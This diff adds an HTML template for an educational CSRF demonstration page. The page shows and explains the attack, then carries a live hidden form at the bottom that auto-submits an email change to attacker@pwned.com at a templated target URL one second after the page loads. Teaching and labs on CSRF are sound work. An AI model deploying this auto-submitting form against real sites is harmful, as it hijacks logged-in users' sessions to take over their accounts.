@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>External Site - Suspicious Report</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            background: #f0f0f0;
+            padding: 40px;
+        }
+        
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        
+        h1 {
+            color: #333;
+            margin-bottom: 20px;
+        }
+        
+        .warning {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 20px;
+            margin: 20px 0;
+        }
+        
+        .attack-code {
+            background: #1a1a1a;
+            color: #0f0;
+            padding: 20px;
+            border-radius: 8px;
+            font-family: 'Courier New', monospace;
+            margin: 20px 0;
+            overflow-x: auto;
+        }
+        
+        .status {
+            margin-top: 20px;
+            padding: 15px;
+            background: #e8f5e9;
+            border-radius: 8px;
+            color: #2e7d32;
+            font-weight: bold;
+        }
+        
+        #csrf-form {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🚨 Suspicious External Site</h1>
+        <p>This page simulates an attacker-controlled website.</p>
+        
+        <div class="warning">
+            <h3>⚠️ CSRF Attack in Progress</h3>
+            <p>If you're logged in as admin, your email is being changed RIGHT NOW!</p>
+            <p>This is a simulated attack for educational purposes.</p>
+        </div>
+        
+        <h3>Attack Mechanism:</h3>
+        <div class="attack-code">
+&lt;!-- Hidden form that auto-submits --&gt;
+&lt;form id="csrf-form" method="POST" action="{{ target_url }}"&gt;
+    &lt;input type="hidden" name="email" value="attacker@pwned.com"&gt;
+&lt;/form&gt;
+
+&lt;script&gt;
+    // Auto-submit when page loads
+    document.getElementById('csrf-form').submit();
+&lt;/script&gt;
+        </div>
+        
+        <div class="status" id="status">
+            ⏳ Submitting malicious request...
+        </div>
+        
+        <h3>How This Works:</h3>
+        <ol style="margin: 20px 0; line-height: 1.8;">
+            <li>The victim (admin) is logged in to the target site</li>
+            <li>They visit this malicious page (clicked a link, opened email, etc.)</li>
+            <li>The hidden form automatically submits to the vulnerable endpoint</li>
+            <li>The browser includes the victim's cookies (session) automatically</li>
+            <li>The server processes the request as if the victim intended it</li>
+            <li>The action is performed without the victim's knowledge!</li>
+        </ol>
+        
+        <p style="margin-top: 20px; color: #666;">
+            <strong>Real-world impact:</strong> Password changes, fund transfers, account deletions, privilege escalations, etc.
+        </p>
+    </div>
+    
+    <!-- THE ACTUAL CSRF ATTACK -->
+    <form id="csrf-form" method="POST" action="{{ target_url }}">
+        <input type="hidden" name="email" value="attacker@pwned.com">
+    </form>
+    
+    <script>
+        // Auto-submit after 1 second (to let the user see the page)
+        setTimeout(() => {
+            document.getElementById('status').innerHTML = '🚀 Launching CSRF attack...';
+            document.getElementById('csrf-form').submit();
+        }, 1000);
+    </script>
+</body>
+</html>
